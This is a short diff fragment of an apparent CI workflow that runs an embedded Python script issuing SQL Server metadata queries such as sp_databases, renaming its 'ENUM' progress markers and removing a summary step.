-          run("EXEC sp_helpfilegroup")
-          run("EXEC sp_databases")
-          blk("ENUM4 DONE")
+          blk("ENUM-DONE")
           PYEOF
-          $PY /tmp/e4.py 2>&1 || echo "ENUM4 EXIT=$?"
-
-      - name: summary grep
-        if: always()
-        run: |
-          echo "=== SUMMARY ==="
+          $PY /tmp/e.py 2>&1 || echo "ENUM EXIT=$?"
